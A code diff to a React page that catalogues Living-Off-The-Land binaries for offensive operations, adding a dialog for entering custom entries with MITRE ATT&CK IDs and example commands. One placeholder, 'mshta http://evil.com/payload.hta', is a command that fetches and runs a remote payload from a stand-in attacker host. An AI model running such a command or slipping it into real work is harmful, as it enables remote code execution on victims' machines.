@@ -5,6 +5,7 @@ import * as React from "react";
 import {
   CopyIcon,
   FilterIcon,
+  PlusIcon,
   SearchIcon,
   TerminalIcon,
 } from "lucide-react";
@@ -12,6 +13,11 @@ import {
 import { Badge } from "@/components/ui/badge";
 import { Button } from "@/components/ui/button";
 import { Card, CardContent, CardDescription, CardHeader, CardTitle } from "@/components/ui/card";
+import { Dialog, DialogContent, DialogHeader, DialogTitle, DialogTrigger } from "@/components/ui/dialog";
+import { Input } from "@/components/ui/input";
+import { Label } from "@/components/ui/label";
+import { Select, SelectContent, SelectItem, SelectTrigger, SelectValue } from "@/components/ui/select";
+import { Textarea } from "@/components/ui/textarea";
 import { t } from "@/i18n";
 
 type OSType = "windows" | "linux" | "macos";
@@ -58,6 +64,8 @@ function OSBadge({ os }: { os: string }) {
 export default function LOLBinsPage() {
   const [activeOS, setActiveOS] = React.useState<OSType | "all">("all");
   const [search, setSearch] = React.useState("");
+  const [addOpen, setAddOpen] = React.useState(false);
+  const [newLol, setNewLol] = React.useState({ name: "", os: "windows" as OSType, category: "", command: "", mitre: "", description: "" });
   const [selectedBin, setSelectedBin] = React.useState<string | null>(null);
 
   const filtered = LOLBINS.filter((lb) => {
@@ -77,6 +85,32 @@ export default function LOLBinsPage() {
             {t("Living Off The Land binaries — legitimate tools for offensive operations")}
           </p>
         </div>
+        <Dialog open={addOpen} onOpenChange={setAddOpen}>
+          <DialogTrigger asChild>
+            <Button><PlusIcon className="mr-2 h-4 w-4" />{t("Add LOLBin")}</Button>
+          </DialogTrigger>
+          <DialogContent className="sm:max-w-md">
+            <DialogHeader><DialogTitle>{t("Add Custom LOLBin")}</DialogTitle></DialogHeader>
+            <div className="grid gap-4 py-4">
+              <div className="grid grid-cols-2 gap-4">
+                <div className="grid gap-2"><Label>{t("Binary Name")}</Label><Input placeholder="certutil.exe" value={newLol.name} onChange={(e) => setNewLol({ ...newLol, name: e.target.value })} /></div>
+                <div className="grid gap-2"><Label>{t("OS")}</Label>
+                  <Select value={newLol.os} onValueChange={(v) => setNewLol({ ...newLol, os: v as OSType })}>
+                    <SelectTrigger><SelectValue /></SelectTrigger>
+                    <SelectContent>{["windows", "linux", "macos"].map((o) => <SelectItem key={o} value={o}>{o}</SelectItem>)}</SelectContent>
+                  </Select>
+                </div>
+              </div>
+              <div className="grid grid-cols-2 gap-4">
+                <div className="grid gap-2"><Label>{t("Category")}</Label><Input placeholder="Execution, Download..." value={newLol.category} onChange={(e) => setNewLol({ ...newLol, category: e.target.value })} /></div>
+                <div className="grid gap-2"><Label>{t("MITRE ATT&CK")}</Label><Input placeholder="T1218.005" value={newLol.mitre} onChange={(e) => setNewLol({ ...newLol, mitre: e.target.value })} /></div>
+              </div>
+              <div className="grid gap-2"><Label>{t("Description")}</Label><Input placeholder="Execute HTA application" value={newLol.description} onChange={(e) => setNewLol({ ...newLol, description: e.target.value })} /></div>
+              <div className="grid gap-2"><Label>{t("Example Command")}</Label><Textarea className="font-mono text-xs" placeholder="mshta http://evil.com/payload.hta" value={newLol.command} onChange={(e) => setNewLol({ ...newLol, command: e.target.value })} /></div>
+              <Button onClick={() => { console.log("Add LOLBin:", newLol); setAddOpen(false); setNewLol({ name: "", os: "windows", category: "", command: "", mitre: "", description: "" }); }}>{t("Add LOLBin")}</Button>
+            </div>
+          </DialogContent>
+        </Dialog>
       </div>
 
       {/* Stats */}
